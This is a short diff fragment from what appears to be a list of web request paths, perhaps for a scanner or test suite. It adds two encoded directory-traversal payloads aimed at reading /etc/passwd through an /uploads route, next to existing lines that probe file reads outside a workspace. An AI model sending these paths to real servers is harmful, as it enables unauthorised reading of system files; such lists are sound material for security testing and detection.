@@ -4,3 +4,5 @@
 /api/fs/read?allowOutsideWorkspace=true&path=/etc/passwd
 /api/v1/repos/search?limit=1
 /signalk/v2/api/resources/routes/..%2F..%2F..%2F..%2Fpackage.json
+/uploads/..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
